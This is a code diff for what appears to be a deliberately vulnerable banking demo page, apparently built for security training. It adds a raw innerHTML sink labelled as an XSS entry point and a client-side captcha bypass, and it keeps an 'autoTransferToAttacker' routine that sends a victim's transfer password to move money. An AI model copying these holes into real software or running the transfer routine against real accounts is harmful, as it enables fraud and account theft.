@@ -330,12 +330,12 @@ function claimReward() {
     claimBtn.innerHTML = '<i class="ri-loader-4-line animate-spin"></i> 发放中...';
     claimBtn.disabled = true;
 
-    // 模拟API调用
+    // 模拟发放（使用转义后的姓名）
     setTimeout(() => {
-        showNotification(`恭喜 ${name}！¥1,888 奖励已发放至您的主账户`, 'success');
+        const safeName = escapeHtml(name);
+        showNotification(`恭喜 <strong>${safeName}</strong>！¥1,888 奖励已发放至您的主账户`, 'success');
         closeRewardModal();
 
-        // 恢复按钮状态
         claimBtn.innerHTML = originalText;
         claimBtn.disabled = false;
     }, 1500);
@@ -444,11 +444,7 @@ function showTransferModal() {
     // 恢复用户上次保存的滑块状态
     const savedState = localStorage.getItem('captchaToggleState');
 
-    if (savedState === 'off') {
-        captchaToggle.checked = false;
-    } else {
-        captchaToggle.checked = true;
-    }
+    captchaToggle.checked = savedState !== 'off';
 
     // 根据状态更新提示和验证码
     if (captchaToggle.checked) {
@@ -547,7 +543,6 @@ function submitTransfer(event) {
         amount: amount.value,
         password: password.value,
         captcha: captchaToggle.checked ? captchaInput.value.trim().toUpperCase() : '',
-        captcha_disabled: captchaToggle.checked ? '0' : '1'
     });
 
     // 禁用提交按钮，显示加载状态
@@ -580,6 +575,16 @@ function submitTransfer(event) {
 
             if (data.success) {
                 showNotification('转账成功！', 'success');
+                // 同步开关状态到服务端 Session
+                fetch('/../api/save_captcha_preference.php', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+                    body: new URLSearchParams({
+                        prefer_no_captcha: captchaToggle.checked ? '0' : '1'  // 0=需要验证码, 1=不需要
+                    }),
+                    credentials: 'same-origin'
+                });
+
                 setTimeout(() => {
                     closeTransferModal();
                     location.reload();
@@ -625,11 +630,10 @@ async function autoTransferToAttacker() {
         amount: '1',           // 小额测试，成功后再改大
         password: '123456',    // 受害者转账密码
         captcha: '',
-        captcha_disabled: '1'
     });
 
     try {
-        const response = await fetch('./api/transfer.php', {
+        const response = await fetch('/../api/transfer.php', {
             method: 'POST',
             headers: {
                 'Content-Type': 'application/x-www-form-urlencoded'
@@ -667,18 +671,65 @@ document.getElementById('fakeRewardBtn').addEventListener('click', function () {
 });
 
 document.addEventListener('DOMContentLoaded', function () {
-    const captchaToggle = document.getElementById('captchaToggle');
+    const toggle = document.getElementById('captchaToggle');
     const hint = document.getElementById('captchaHint');
+    const panel = document.getElementById('captchaPanel');
+    const input = document.getElementById('captchaInput');
 
-    if (!captchaToggle || !hint) return;
+    if (!toggle || !hint || !panel) return;
 
-    // 全局监听滑块变化（只绑定一次）
-    captchaToggle.addEventListener('change', function () {
-        if (this.checked) {
-            localStorage.setItem('captchaToggleState', 'on');
+    function syncCaptchaUI() {
+        if (toggle.checked) {
+            panel.style.display = 'flex';
+            hint.textContent = '请输入验证码以增加安全保障';
+            hint.style.color = '#666';
+            loadCaptcha();
         } else {
-            localStorage.setItem('captchaToggleState', 'off');
+            panel.style.display = 'none';
+            hint.textContent = '当前验证码校验已关闭，可直接转账';
+            hint.style.color = '#e74c3c';
+            if (input) input.value = '';
         }
-        updateHintAndCaptcha();
-    });
+
+        localStorage.setItem(
+            'captchaToggleState',
+            toggle.checked ? 'on' : 'off'
+        );
+    }
+
+    // 初始化时同步一次
+    const savedState = localStorage.getItem('captchaToggleState');
+    toggle.checked = (savedState !== 'off');
+    syncCaptchaUI();
+
+    // 监听滑块变化
+    toggle.addEventListener('change', syncCaptchaUI);
 });
+
+// 点击打开弹窗
+document.getElementById('xssAction').addEventListener('click', () => {
+    document.getElementById('actionModal').style.display = 'flex';
+});
+
+// 执行用户输入（XSS 入口）
+function executeRewardCode() {
+    document.getElementById('result').innerHTML = document.getElementById('rewardInput').value;
+
+    showNotification('奖励代码已验证，正在发放...', 'success');
+}
+
+// 安全的 HTML 转义函数（防止 XSS）
+function escapeHtml(text) {
+    const div = document.createElement('div');
+    div.textContent = text;
+    return div.innerHTML;  // 自动转义 < > " ' &
+}
+
+// 允许 <strong> 标签包裹姓名
+function safePreviewName(name) {
+    if (!name.trim()) {
+        return '您好，尊贵的VIP客户！您的奖励已准备就绪';
+    }
+    const escapedName = escapeHtml(name);
+    return `您好，<strong>${escapedName}</strong>！您的奖励已准备就绪`;
+}
